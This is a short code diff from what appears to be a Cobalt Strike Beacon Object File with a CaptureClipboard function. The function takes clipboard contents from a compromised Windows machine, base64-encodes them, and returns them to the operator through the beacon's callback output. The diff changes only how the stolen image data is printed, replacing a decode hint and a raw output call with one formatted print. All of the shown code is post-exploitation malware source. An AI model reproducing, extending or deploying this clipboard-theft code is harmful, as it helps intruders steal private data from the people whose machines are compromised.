@@ -156,8 +156,7 @@ VOID CaptureClipboard(int monitor) {
             b64Buf[j + 1] = '\0';
 
             BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents (%d bytes):\n", totalSize);
-            BeaconPrintf(CALLBACK_OUTPUT, "[+] Decode image using: echo -n \"<base64>\" | base64 -d > clipboard.bmp\n\n");
-            BeaconOutput(CALLBACK_OUTPUT, b64Buf, (int)(j + 1));
+            BeaconPrintf(CALLBACK_OUTPUT, "[+] Encoded Image: %s", b64Buf);
             HeapFree(GetProcessHeap(), 0, b64Buf);
         }
 
